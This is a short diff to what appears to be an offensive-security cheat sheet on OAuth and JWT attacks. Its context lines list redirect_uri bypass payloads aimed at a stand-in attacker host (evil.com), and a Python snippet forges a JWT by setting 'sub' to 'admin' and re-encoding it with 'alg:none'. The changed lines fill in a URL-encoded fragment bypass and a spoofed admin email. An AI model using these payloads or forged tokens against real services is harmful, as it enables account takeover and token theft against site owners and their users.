@@ -41,7 +41,7 @@ params = {
 # Common redirect_uri bypasses:
 # https://target.com/callback?next=https://evil.com
 # https://target.com/callback/../@evil.com
-# https://target.com/<EMAIL-REDACTED>  (fragment)
+# https://target.com/callback%23@evil.com  (fragment)
 # https://target.com/callback/.evil.com
 # https://target.com.evil.com  (subdomain)
 ```
@@ -56,7 +56,7 @@ header, payload, sig = token.split(".")
 # Decode and modify
 payload_data = json.loads(base64.urlsafe_b64decode(payload + "=="))
 payload_data["sub"] = "admin"
-payload_data["email"] = "<EMAIL-REDACTED>"
+payload_data["email"] = "admin@target.com"
 
 # Re-encode with alg:none
 new_header = base64.urlsafe_b64encode(json.dumps({"alg": "none", "typ": "JWT"}).encode()).rstrip(b"=")
